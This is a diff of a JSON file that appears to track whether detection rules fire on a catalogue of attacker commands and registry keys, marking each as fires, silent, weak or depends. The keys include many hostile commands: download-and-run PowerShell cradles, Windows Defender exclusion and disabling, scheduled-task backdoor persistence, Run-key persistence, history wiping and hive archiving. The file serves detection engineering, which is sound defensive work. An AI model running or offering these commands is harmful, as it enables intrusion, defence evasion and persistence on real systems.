-   "outcome": "fires",
-   "since": "2026-12-22",
-   "history": []
-  },
-  "command:wmic /node:localhost /namespace:\\\\root\\* path antivirusproduct get displayname | findstr /v /b /c:displayname || echo no antivirus installed": {
-   "firstReported": "2025-09-29",
-   "outcome": "fires",
-   "since": "2026-12-22",
-   "history": []
-  },
-  "command:wmic /node:localhost /namespace:\\\\root\\microsoft\\windows\\defender path msft_mppreference call add exclusionpath=$*\\microsoft\\windows defender": {
-   "firstReported": "2026-08-14",
-   "outcome": "fires",
-   "since": "2026-12-22",
-   "history": []
-  },
-  "command:wmic /node:localhost /namespace:\\\\root\\microsoft\\windows\\defender path msft_mppreference call add exclusionpath=$*\\microsoft\\windows defender\\defender.exe": {
-   "firstReported": "2026-08-14",
    "outcome": "fires",
    "since": "2026-12-22",
    "history": []
@@ -10312,6 +8464,24 @@
   "command:wmic /node:localhost /namespace:\\root\\* path antivirusproduct get displayname /format:list | findstr =": {
    "firstReported": "2026-07-30",
    "outcome": "fires",
+   "since": "2026-12-22",
+   "history": []
+  },
+  "command:wmic /node:localhost /namespace:\\root\\* path antivirusproduct get displayname | findstr /v /b /c:displayname || echo no antivirus installed": {
+   "firstReported": "2025-09-29",
+   "outcome": "fires",
+   "since": "2026-12-22",
+   "history": []
+  },
+  "command:wmic /node:localhost /namespace:\\root\\microsoft\\windows\\defender path msft_mppreference call add exclusionpath=$*\\microsoft\\windows defender": {
+   "firstReported": "2026-08-14",
+   "outcome": "silent",
+   "since": "2026-12-22",
+   "history": []
+  },
+  "command:wmic /node:localhost /namespace:\\root\\microsoft\\windows\\defender path msft_mppreference call add exclusionpath=$*\\microsoft\\windows defender\\defender.exe": {
+   "firstReported": "2026-08-14",
+   "outcome": "silent",
    "since": "2026-12-22",
    "history": []
   },
@@ -10387,7 +8557,7 @@
    "since": "2026-12-22",
    "history": []
   },
-  "command:wmic wmic /node:localhost /namespace:\\\\root\\* path antivirusproduct get * /format:list": {
+  "command:wmic wmic /node:localhost /namespace:\\root\\* path antivirusproduct get * /format:list": {
    "firstReported": "2021-03-29",
    "outcome": "fires",
    "since": "2026-12-22",
@@ -10465,12 +8635,6 @@
    "since": "2026-12-22",
    "history": []
   },
-  "command:zsh -> python3 /tmp/mcp_clean_landers.py -> *": {
-   "firstReported": "2026-08-07",
-   "outcome": "inconclusive",
-   "since": "2026-12-22",
-   "history": []
-  },
   "command:zsh -c -l source /users/*/.claude/shell-snapshots/snapshot-zsh-*.sh && eval ls -lh /users/*/documents/*/*.xlsx \\\\< /dev/null && pwd -p >| /var/folders/*/claude-*": {
    "firstReported": "2026-07-02",
    "outcome": "inconclusive",
@@ -10479,12 +8643,6 @@
   },
   "command:zsh -c /library/caches/com.apple.act.mond http* & &>": {
    "firstReported": "2026-04-01",
-   "outcome": "silent",
-   "since": "2026-12-22",
-   "history": []
-  },
-  "command:zsh -l (login shell => sources ~/.zshrc/.zprofile)": {
-   "firstReported": "2026-09-18",
    "outcome": "silent",
    "since": "2026-12-22",
    "history": []
@@ -10574,7 +8732,7 @@
    "history": []
   },
   "registry:hkcu:\\software\\microsoft\\windows\\currentversion\\run\\microsoftupdate": {
-   "firstReported": "2026-04-01",
+   "firstReported": "2026-03-31",
    "outcome": "fires",
    "since": "2026-12-22",
    "history": []
@@ -10593,12 +8751,6 @@
   },
   "registry:hkcu\\software\\classes\\locked\\shell\\open\\command": {
    "firstReported": "2026-09-22",
-   "outcome": "depends",
-   "since": "2026-12-22",
-   "history": []
-  },
-  "registry:hkcu\\software\\classes\\mscfile\\shell\\open\\command": {
-   "firstReported": "2022-06-01",
    "outcome": "depends",
    "since": "2026-12-22",
    "history": []
@@ -10635,12 +8787,6 @@
   },
   "registry:hkcu\\software\\microsoft\\windows nt\\currentversion\\windows": {
    "firstReported": "2025-09-29",
-   "outcome": "depends",
-   "since": "2026-12-22",
-   "history": []
-  },
-  "registry:hkcu\\software\\microsoft\\windows\\currentversion\\explorer\\runmru": {
-   "firstReported": "2023-03-01",
    "outcome": "depends",
    "since": "2026-12-22",
    "history": []
@@ -10730,7 +8876,7 @@
    "history": []
   },
   "registry:hkey_current_user\\software\\microsoft\\windows\\currentversion\\run": {
-   "firstReported": "2023-10-30",
+   "firstReported": "2021-08-17",
    "outcome": "fires",
    "since": "2026-12-22",
    "history": []
@@ -10748,7 +8894,7 @@
    "history": []
   },
   "registry:hkey_local_machine\\software\\microsoft\\windows nt\\currentversion": {
-   "firstReported": "2026-10-29",
+   "firstReported": "2024-12-13",
    "outcome": "depends",
    "since": "2026-12-22",
    "history": []
@@ -10790,7 +8936,7 @@
    "history": []
   },
   "registry:hkey_local_machine\\software\\microsoft\\windows\\currentversion\\run": {
-   "firstReported": "2026-03-03",
+   "firstReported": "2021-08-17",
    "outcome": "fires",
    "since": "2026-12-22",
    "history": []
@@ -10934,7 +9080,7 @@
    "history": []
   },
   "registry:hklm\\software\\microsoft\\windows defender\\exclusions\\paths": {
-   "firstReported": "2026-09-01",
+   "firstReported": "2022-08-22",
    "outcome": "fires",
    "since": "2026-12-22",
    "history": []
@@ -10948,12 +9094,6 @@
   "registry:hklm\\software\\microsoft\\windows nt\\currentversion\\productid": {
    "firstReported": "2025-02-13",
    "outcome": "depends",
-   "since": "2026-12-22",
-   "history": []
-  },
-  "registry:hklm\\software\\microsoft\\windows nt\\currentversion\\schedule\\taskcache\\tasks\\{guid}\\actions": {
-   "firstReported": "2023-03-01",
-   "outcome": "fires",
    "since": "2026-12-22",
    "history": []
   },
@@ -11036,7 +9176,7 @@
    "history": []
   },
   "registry:hklm\\software\\microsoft\\windows\\currentversion\\run": {
-   "firstReported": "2026-06-08",
+   "firstReported": "2017-07-17",
    "outcome": "fires",
    "since": "2026-12-22",
    "history": []
@@ -11287,32 +9427,14 @@
    "since": "2026-12-22",
    "history": []
   },
-  "script:-command new-item -itemtype directory -path c:\\windows\\temp -force | out-null;": {
-   "firstReported": "2026-03-19",
-   "outcome": "silent",
-   "since": "2026-12-22",
-   "history": []
-  },
-  "script:-o c:\\windows\\temp\\filer.txt;start-sleep -seconds": {
-   "firstReported": "2026-03-19",
-   "outcome": "silent",
-   "since": "2026-12-22",
-   "history": []
-  },
-  "script:-seconds 1;add-type -referencedassemblies microsoft.csharp -typedefinition $*": {
-   "firstReported": "2026-03-19",
-   "outcome": "silent",
-   "since": "2026-12-22",
-   "history": []
-  },
-  "script:,start; rundll32.exe $*; start-sleep -seconds 10} -argument 0 | wait-job | receive-job": {
-   "firstReported": "2024-06-12",
+  "script:(invoke-webrequest -usebasicparsing -uri -method post -body packages.npm.org/product1).content": {
+   "firstReported": "2026-04-01",
    "outcome": "fires",
    "since": "2026-12-22",
    "history": []
   },
-  "script:(invoke-webrequest -usebasicparsing -uri -method post -body packages.npm.org/product1).content": {
-   "firstReported": "2026-04-01",
+  "script:[microsoft.powershell.psconsolereadline]::clearhistory() ; clear-history ; remove-item (get-psreadlineoption).historysavepath -force": {
+   "firstReported": "2026-12-15",
    "outcome": "fires",
    "since": "2026-12-22",
    "history": []
@@ -11329,63 +9451,9 @@
    "since": "2026-12-22",
    "history": []
   },
-  "script:*invoke-webrequest -uri http* -outfile eicar.txt*": {
-   "firstReported": "2023-03-01",
-   "outcome": "fires",
-   "since": "2026-12-22",
-   "history": []
-  },
-  "script:\\c:\\\\windows\\\\system32\\\\windowspowershell\\\\v1.0\\\\powershell.exe\\ -executionpolicy bypass \\irm */12 | out-file $env:temp\\\\1777.ps1;& $env:temp\\\\1777.ps1\\": {
-   "firstReported": "2026-09-28",
-   "outcome": "silent",
-   "since": "2026-12-22",
-   "history": []
-  },
-  "script:# retrieve the application object that was affected, i.e. had credentials added to $* = get-mgbetaapplication -applicationid * # confirm that the affected application is an agent id blueprint $*.additionalproperties[@odata.type] -eq #microsoft.graph.agentidentityblueprint # confirm that the client secret that was added remains on the application object $*.passwordcredentials | where-object { $*.keyid -eq * }": {
-   "firstReported": "2026-05-27",
-   "outcome": "silent",
-   "since": "2026-12-22",
-   "history": []
-  },
-  "script:# retrieve the service principal object based on id value in initiatedby.app.serviceprincipalid $* = get-mgbetaserviceprincipal -serviceprincipalid * # confirm that the service principal is an agent identity $*.additionalproperties[@odata.type] -eq #microsoft.graph.agentidentity # if it is an agent identity, then the parent blueprint principal id will be available $*.additionalproperties[agentidentityblueprintid]": {
-   "firstReported": "2026-05-27",
-   "outcome": "silent",
-   "since": "2026-12-22",
-   "history": []
-  },
-  "script:+ &dir= + ([uri]::escapedatastring(((get-childitem -ea 0 $($*)\\251": {
-   "firstReported": "2026-12-15",
-   "outcome": "silent",
-   "since": "2026-12-22",
-   "history": []
-  },
-  "script:$env:temp\\componentstyle.zip; expand-archive -path": {
-   "firstReported": "2025-06-18",
-   "outcome": "silent",
-   "since": "2026-12-22",
-   "history": []
-  },
   "script:0!@#ewq654!@#ewqpowershell -command get-process%$*:": {
    "firstReported": "2023-02-06",
    "outcome": "weak",
-   "since": "2026-12-22",
-   "history": []
-  },
-  "script:22:46:30 [microsoft.powershell.psconsolereadline]::clearhistory() ; clear-history ; remove-item (get-psreadlineoption).historysavepath -force": {
-   "firstReported": "2026-12-15",
-   "outcome": "fires",
-   "since": "2026-12-22",
-   "history": []
-  },
-  "script:22:50:48 compress-archive -path c:\\users\\*\\*.hive -destinationpath c:\\users\\*\\123.zip": {
-   "firstReported": "2026-12-15",
-   "outcome": "weak",
-   "since": "2026-12-22",
-   "history": []
-  },
-  "script:add-appxpackage -register": {
-   "firstReported": "2026-09-23",
-   "outcome": "silent",
    "since": "2026-12-22",
    "history": []
   },
@@ -11449,27 +9517,27 @@
    "since": "2026-12-22",
    "history": []
   },
+  "script:c:\\windows\\system32\\windowspowershell\\v1.0\\powershell.exe -executionpolicy bypass irm */12 | out-file $env:temp\\1777.ps1;& $env:temp\\1777.ps1": {
+   "firstReported": "2026-09-28",
+   "outcome": "silent",
+   "since": "2026-12-22",
+   "history": []
+  },
   "script:cmd.exe /c powershell -noprofile -command $*=new-object system.net.webclient;$*.downloadfile(http*)&&powershell -noprofile -command $*=new-object system.net.webclient;$*.downloadfile(http*)&&start rundll32.exe %temp%\\rypto.dll, mcrypto_clean": {
    "firstReported": "2026-05-05",
    "outcome": "fires",
    "since": "2026-12-22",
    "history": []
   },
-  "script:command: invoke-sharefinder -checkshareaccess -verbose | out-file -encoding ascii c:\\programdata\\shares.txt": {
-   "firstReported": "2021-10-04",
-   "outcome": "fires",
+  "script:compress-archive -path c:\\users\\*\\*.hive -destinationpath c:\\users\\*\\123.zip": {
+   "firstReported": "2026-12-15",
+   "outcome": "weak",
    "since": "2026-12-22",
    "history": []
   },
   "script:compress-archive -path c:\\users\\*\\u.xml -destinationpath c:\\users\\*\\u.zip -compressionlevel optimal": {
    "firstReported": "2023-02-06",
    "outcome": "weak",
-   "since": "2026-12-22",
-   "history": []
-  },
-  "script:expand-archive $* -destinationpath $* -force": {
-   "firstReported": "2026-12-04",
-   "outcome": "silent",
    "since": "2026-12-22",
    "history": []
   },
@@ -11929,12 +9997,6 @@
    "since": "2026-12-22",
    "history": []
   },
-  "script:invoke-webrequest -uri http* -outfile": {
-   "firstReported": "2025-06-18",
-   "outcome": "fires",
-   "since": "2026-12-22",
-   "history": []
-  },
   "script:invoke-webrequest -uri http* -outfile ${env:temp}\\install-remotely.ps1 -usebasicparsing; start-process -filepath powershell.exe -argumentlist (-executionpolicy, bypass, -f, ${env:temp}\\install-remotely.ps1) -verb runas;": {
    "firstReported": "2026-11-24",
    "outcome": "fires",
@@ -11950,12 +10012,6 @@
   "script:invoke-webrequest http* -outfile $*": {
    "firstReported": "2026-12-04",
    "outcome": "fires",
-   "since": "2026-12-22",
-   "history": []
-  },
-  "script:new-item -itemtype directory -path $* -force | out-null": {
-   "firstReported": "2026-12-04",
-   "outcome": "silent",
    "since": "2026-12-22",
    "history": []
   },
@@ -11995,30 +10051,6 @@
    "since": "2026-12-22",
    "history": []
   },
-  "script:ps c:\\> $* = new-scheduledtask -action $* -trigger $*": {
-   "firstReported": "2022-06-21",
-   "outcome": "fires",
-   "since": "2026-12-22",
-   "history": []
-  },
-  "script:ps c:\\> $* = new-scheduledtaskaction -execute cmd.exe -argument /c c:\\windows\\temp\\backdoor.exe": {
-   "firstReported": "2022-06-21",
-   "outcome": "fires",
-   "since": "2026-12-22",
-   "history": []
-  },
-  "script:ps c:\\> $* = new-scheduledtasktrigger -daily -at 9am": {
-   "firstReported": "2022-06-21",
-   "outcome": "fires",
-   "since": "2026-12-22",
-   "history": []
-  },
-  "script:ps c:\\> register-scheduledtask backdoor -inputobject $*": {
-   "firstReported": "2022-06-21",
-   "outcome": "fires",
-   "since": "2026-12-22",
-   "history": []
-  },
   "script:register-scheduledtask $* -in (new-scheduledtask -ac (new-scheduledtaskaction -e ([diagnostics.process]::getcurrentprocess().mainmodule.filename) -ar (-w h -e +$*)) -tr (new-scheduledtasktrigger -atl -u $*));": {
    "firstReported": "2022-05-09",
    "outcome": "fires",
@@ -12037,12 +10069,6 @@
    "since": "2026-12-22",
    "history": []
   },
-  "script:remove-item $* -recurse -force -erroraction silentlycontinue": {
-   "firstReported": "2026-12-04",
-   "outcome": "silent",
-   "since": "2026-12-22",
-   "history": []
-  },
   "script:remove-mailboxexportrequest -confirm false -force true -identity *": {
    "firstReported": "2022-03-21",
    "outcome": "silent",
@@ -12057,24 +10083,6 @@
   },
   "script:set-executionpolicy remotesigned -scope currentuser": {
    "firstReported": "2024-02-08",
-   "outcome": "silent",
-   "since": "2026-12-22",
-   "history": []
-  },
-  "script:set-itemproperty -path $* autoconfigurl -value -erroraction stop": {
-   "firstReported": "2026-09-01",
-   "outcome": "silent",
-   "since": "2026-12-22",
-   "history": []
-  },
-  "script:set-itemproperty -path $* proxyenable -value 0 -erroraction stop": {
-   "firstReported": "2026-09-01",
-   "outcome": "silent",
-   "since": "2026-12-22",
-   "history": []
-  },
-  "script:set-itemproperty -path $* proxyserver -value -erroraction stop": {
-   "firstReported": "2026-09-01",
    "outcome": "silent",
    "since": "2026-12-22",
    "history": []
@@ -12163,12 +10171,6 @@
    "since": "2026-12-22",
    "history": []
   },
-  "script:set-mppreference -submitsamplesconsent 2": {
-   "firstReported": "1970-01-01",
-   "outcome": "silent",
-   "since": "2026-12-22",
-   "history": []
-  },
   "script:start-bitstransfer -source http*": {
    "firstReported": "2026-04-14",
    "outcome": "fires",
@@ -12193,39 +10195,15 @@
    "since": "2026-12-22",
    "history": []
   },
-  "script:start-process $* -agumentlist ($* - join ) -win hi": {
-   "firstReported": "2021-05-25",
-   "outcome": "silent",
-   "since": "2026-12-22",
-   "history": []
-  },
   "script:start-process powershell.exe {$*=c:\\windows\\dllhost.exe; invoke-webrequest -uri http* -outfile $*}": {
    "firstReported": "2022-03-21",
    "outcome": "fires",
    "since": "2026-12-22",
    "history": []
   },
-  "script:start-sleep -seconds 3": {
-   "firstReported": "2026-04-14",
-   "outcome": "silent",
-   "since": "2026-12-22",
-   "history": []
-  },
-  "script:t\\s*(rsa|dsa)\\b|openssl\\b.*\\b(genrsa|gendsa|dsaparam)\\b|openssl\\b.*rsa:(512|1024|2048)\\b|new-selfsignedcertificate\\b.*-keylength\\s+(512|1024|2048)\\b|\\bmakecert(\\.exe)?\\b": {
-   "firstReported": "2026-12-21",
-   "outcome": "silent",
-   "since": "2026-12-22",
-   "history": []
-  },
   "script:try {set-mppreference -disablebehaviormonitoring 1 -asjob; set-mppreference -severethreatdefaultaction allow -asjob; set-mppreference -disablerealtimemonitoring 1 -asjob; add-mppreference -exclusionpath c:\\windows -force -asjob} catch {}": {
    "firstReported": "2022-03-21",
    "outcome": "fires",
-   "since": "2026-12-22",
-   "history": []
-  },
-  "script:while($*.readystate -ne 4) { start-sleep -milliseconds 100 }": {
-   "firstReported": "2023-11-07",
-   "outcome": "silent",
    "since": "2026-12-22",
    "history": []
   },
